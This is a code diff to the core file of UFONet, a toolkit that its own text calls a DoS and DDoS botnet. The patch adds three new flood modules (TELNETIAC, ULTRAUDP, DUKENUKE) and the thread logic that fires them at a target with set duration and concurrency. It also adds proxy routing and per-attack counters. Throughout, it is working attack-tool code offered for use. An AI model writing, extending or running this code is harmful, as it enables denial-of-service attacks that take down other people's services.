@@ -73,6 +73,9 @@ from core.mods.sackpanic import SACKPANIC
 from core.mods.getbulk import GETBULK
 from core.mods.rudy import RUDY
 from core.mods.pipeline import PIPELINE
+from core.mods.telnetiac import TELNETIAC
+from core.mods.ultraudp import ULTRAUDP
+from core.mods.dukenuke import DUKENUKE
 
 DEBUG = False # use 'True' for detailed traceback
 
@@ -207,8 +210,8 @@ class UFONet(object):
             ("    |-> FRAGGLE    |-> SNIPER",                  "    |-> UFOUDP      |-> SLOWREAD"),
             ("    |-> MEMCACHED  |-> CHARGEN",                 "    |-> GOLDENEYE   |-> RAPIDRESET"),
             ("    |-> CLDAP      |-> SSDP",                    "    |-> PIPELINE    |-> RUDY"),
-            ("    |-> QOTD       |-> TFTP",                    "    |-> FINFLOOD"),
-            ("    |-> WSDISCO    |-> COAP",                    ""),
+            ("    |-> QOTD       |-> TFTP",                    "    |-> FINFLOOD    |-> TELNETIAC"),
+            ("    |-> WSDISCO    |-> COAP",                    "    |-> ULTRAUDP    |-> DUKENUKE"),
             ("    |-> MSSQL      |-> ARMS",                    ""),
             ("    |-> PLEX       |-> NETBIOS",                 ""),
             ("    |-> RIPV1      |-> MIDDLEBOX",               ""),
@@ -216,7 +219,7 @@ class UFONet(object):
             ("",                                               ""),
         ]
         alien = [
-            r"         ·          .____.            ·         ",
+            r"          ·         .____.       ·              ",
             r"          ||        / /\ \      ||              ",
             r"        -(00)-     + (XX) +   -(00)-            ",
             r"   ||     ||   O ==*~~~~~~*== 0 ||        ||    ",
@@ -225,9 +228,9 @@ class UFONet(object):
             r"     O+!$(O)! (O)  0'----'0  (O) !(O)$!+O       ",
             r"       |OO OO|  .''.( xx ).''.  |OO OO|         ",
             r"      **+***.'.'  +X|'..'|X+  '.'***+**.        ",
-            r"     .-.  .' /'--.__|_00_|__.--'\ '.  .-.       ",
-            r"   +(O).)-|0|  \   x| ## |x   /  |0|-(.(O)+     ",
-            r"     `-'  '-'-._'-./ -00- \.-'_.-'-'  `-'       ",
+            r"<==  .-.  .' /'--.__|_00_|__.--'\ '.  .-.  ==>",
+            r"[O=+(O).)-|0|  \   x| ## |x   /  |0|-(.(O)+=O]",
+            r"<==  `-'  '-'-._'-./ -00- \.-'_.-'-'  `-'  ==>",
             r"        _ | ||  '-.___||___.-'  || | _          ",
             r"     .' _ | ||==O |   __   | O==|| | _ '.       ",
             r"    / .' ''.|  || | /_00_\ | ||  |.'' '. \      ",
@@ -240,7 +243,7 @@ class UFONet(object):
         box = L + 1 + R
         empty_line = "||" + (" " * box) + "||"
         url = "-> [ UFONet: https://ufonet.03c8.net ] <-"
-        info = "+ Class: W4R-OPS / " + str(self.mothership_model) + " +"
+        info = "+ Class: AC4B-OPS / " + str(self.mothership_model) + " +"
         box_lines = [sep, cell("", "")]
         for lr, rr in rows:
             box_lines.append(cell(lr, rr))
@@ -263,9 +266,9 @@ class UFONet(object):
             if isinstance(bl, tuple):
                 text, cls = bl
                 leftcol = left if left.strip() else cls
-                print(leftcol.ljust(48) + text)
+                print(("  " + leftcol).ljust(53) + text)
             else:
-                print(left.ljust(48) + bl)
+                print(("  " + left).ljust(53) + bl)
         print("")
 
     def banner(self):
@@ -329,7 +332,7 @@ class UFONet(object):
 
     def _dump_bug_report_template(self, runner_stdout):
         import platform
-        version = "2.1 (W4Rr00M)"
+        version = "2.2 (Ali3n AC4d3My B0Tn€T)"
         try:
             with open(os.path.join('docs', 'VERSION'), 'r', encoding='utf-8') as f:
                 last = [l.strip() for l in f.readlines() if l.strip() and not l.strip().startswith(('Date', '-'))]
@@ -442,7 +445,7 @@ class UFONet(object):
         ip_re = re.compile(r'^\s*(\d+\.\d+\.\d+\.\d+)\s*$')
         for url in services:
             try:
-                txt = urllib.request.urlopen(url, timeout=5, context=self.ctx).read().decode('utf-8', errors='replace')
+                txt = urllib.request.urlopen(url, timeout=5).read().decode('utf-8', errors='replace')
                 m = ip_re.match(txt)
                 if m:
                     return m.group(1)
@@ -512,7 +515,7 @@ class UFONet(object):
 
         if options.ai_agent:
             print("""
-=== UFONet 2.1 [W4R] W4Rr00M -- context for an AI agent ===
+=== UFONet 2.2 [AC4B] Ali3n AC4d3My B0Tn€T -- context for an AI agent ===
 
 UFONet - is a free software, P2P and cryptographic -disruptive toolkit- that allows to
 perform DoS and DDoS attacks; on the Layer 7 (APP/HTTP) through the exploitation of Open
@@ -791,6 +794,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             options.tftp, options.wsdisco, options.coap, options.mssql, options.middlebox,
             options.finflood, options.arms, options.plex, options.netbios, options.ripv1,
             options.rapidreset, options.slowread, options.goldeneye,
+            options.telnetiac, options.ultraudp, options.dukenuke,
         ]):
             try:
                 from core._botnet import is_placeholder as _is_ph
@@ -829,6 +833,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 options.tftp, options.wsdisco, options.coap, options.mssql, options.middlebox,
                 options.finflood, options.arms, options.plex, options.netbios, options.ripv1,
                 options.rapidreset, options.slowread, options.goldeneye,
+            options.telnetiac, options.ultraudp, options.dukenuke,
             ])
             if not _extras_present:
                 self.banner()
@@ -896,9 +901,13 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 _file = _v2_raw_files.get(_flag)
                 if _file and not _has_real(_file):
                     _mods_skipped.append(_flag)
-                    _cls().attacking(_attack_target, _rounds)
+                    try:
+                        _cls().attacking(_attack_target, _rounds)
+                    except Exception:
+                        pass
                     continue
                 _mods_fired.append(_flag)
+                self._bump_stat(_flag)
                 if not _banner_shown:
                     self.banner()
                     _banner_shown = True
@@ -927,13 +936,53 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                     self.banner()
                     _banner_shown = True
                 if _label == 'GOLDENEYE':
-                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy))
+                    _req_timeout = options.timeout if options.timeout and options.timeout > 0 else 5
+                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy, _req_timeout))
                 else:
                     _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
                 _t.daemon = True
                 _t.start()
                 _v2_threads.append((_flag, _t))
                 _mods_fired.append(_flag)
+                self._bump_stat(_flag)
+
+        _max_timed = 0
+        _allow_priv = bool(getattr(options, 'allowprivate', False))
+        try:
+            _workers = int(getattr(options, 'networkers', None) or 32)
+        except Exception:
+            _workers = 32
+        _v2_timed = [
+            ('telnetiac', options.telnetiac, 'TELNETIAC', TELNETIAC),
+            ('ultraudp',  options.ultraudp,  'ULTRAUDP',  ULTRAUDP),
+            ('dukenuke',  options.dukenuke,  'DUKENUKE',  DUKENUKE),
+        ]
+        for _flag, _val, _label, _cls in _v2_timed:
+            if not _val or not _attack_target:
+                continue
+            try:
+                _secs = int(_val)
+            except Exception:
+                _secs = 60
+            if _secs < 1:
+                _secs = 60
+            try:
+                _inst = _cls(concurrency=_workers, allow_private=_allow_priv)
+            except Exception as _e:
+                print("[Error] [AI] [" + _label + "] (--" + _flag + ") invalid options -> [" + str(_e) + "]")
+                _mods_skipped.append(_flag)
+                continue
+            if _secs > _max_timed:
+                _max_timed = _secs
+            if not _banner_shown:
+                self.banner()
+                _banner_shown = True
+            _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _secs))
+            _t.daemon = True
+            _t.start()
+            _v2_threads.append((_flag, _t))
+            _mods_fired.append(_flag)
+            self._bump_stat(_flag)
 
         _legacy_extras = [
             ('loic',     options.loic,     LOIC,     'http_with_proxy'),
@@ -971,17 +1020,26 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                     self.banner()
                     _banner_shown = True
                 _legacy_fired = True
+            try:
+                _inst = _cls()
+            except Exception as _e:
+                print("[Error] [AI] [" + str(_flag) + "] invalid options -> [" + str(_e) + "]")
+                _mods_skipped.append(_flag)
+                continue
             if _kind == 'http_with_proxy':
-                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy))
+                _req_timeout = options.timeout if options.timeout and options.timeout > 0 else 5
+                _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _rounds, options.proxy, _req_timeout))
             else:
-                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
+                _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _rounds))
             _t.daemon = True
             _t.start()
             _legacy_threads.append(_t)
             _legacy_labels.append(_flag)
+            if not _zombie_thread_started:
+                self._bump_stat(_flag)
             setattr(options, _flag, None)
         _all_threads = list(_v2_threads) + [(_legacy_labels[_i], _t) for _i, _t in enumerate(_legacy_threads)]
-        _legacy_deadline = time.time() + 30
+        _legacy_deadline = time.time() + max(30, _max_timed + 15)
         for _flag, _t in _all_threads:
             _remaining = max(0.1, _legacy_deadline - time.time())
             _t.join(timeout=_remaining)
@@ -1281,9 +1339,12 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
 
     def proxy_transport(self, proxy):
         proxy_url = self.extract_proxy(proxy)
-        proxy = urllib.request.ProxyHandler({'https': proxy_url})
-        opener = urllib.request.build_opener(proxy)
+        proxy_full = "http://" + proxy_url
+        handler = urllib.request.ProxyHandler({'http': proxy_full, 'https': proxy_full})
+        opener = urllib.request.build_opener(handler)
         urllib.request.install_opener(opener)
+        for _k in ('HTTP_PROXY', 'HTTPS_PROXY', 'http_proxy', 'https_proxy'):
+            os.environ[_k] = proxy_full
 
     def check_mothership_chargo(self):
         f = open(self.zombies_file)
@@ -1461,6 +1522,22 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         stats_json_file = open(self.mothership_stats_file, "w+")
         stats_json_file.write(json.dumps(data))
         stats_json_file.close()
+
+    def _bump_stat(self, key):
+        try:
+            with open(self.mothership_stats_file, "r") as f:
+                data = json.load(f)
+        except Exception:
+            data = {}
+        try:
+            data[key] = str(int(data.get(key, 0)) + 1)
+        except Exception:
+            data[key] = "1"
+        try:
+            with open(self.mothership_stats_file, "w+") as f:
+                f.write(json.dumps(data))
+        except Exception:
+            pass
 
     def update_loic_stats(self):
         stats_json_file = open(self.mothership_stats_file, "r")
@@ -1680,7 +1757,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             while True:
                 tcpsock.listen(4)
                 (clientsock, (ip, port)) = tcpsock.accept()
-                newthread = ClientThread(ip, port, clientsock)
+                newthread = ClientThread(ip, port, clientsock, host)
                 newthread.start()
         except (KeyboardInterrupt, SystemExit):
             sys.exit()
@@ -2506,13 +2583,16 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         if options.test or options.testall:
             if not options.test:
                 options.test = self.zombies_file
-            f = open(options.test, "w") # re-write list only with zombies ready
-            if zombies_ready:
-                for zombie in zombies_ready:
-                    f.write(zombie + os.linesep)
+            if os.path.islink(options.test):
+                print("\n[Error] [AI] [Control] Output '-t' path is a symlink -> [Aborting write!]\n")
             else:
-                f.write("<TBD:dork-?redirect_uri=>" + os.linesep)
-            f.close()
+                f = open(options.test, "w") # re-write list only with zombies ready
+                if zombies_ready:
+                    for zombie in zombies_ready:
+                        f.write(zombie + os.linesep)
+                else:
+                    f.write("<TBD:dork-?redirect_uri=>" + os.linesep)
+                f.close()
         if options.harvest: # append only new zombies to list
             f = open(self.zombies_file)
             zombies_on_file = f.read().splitlines()
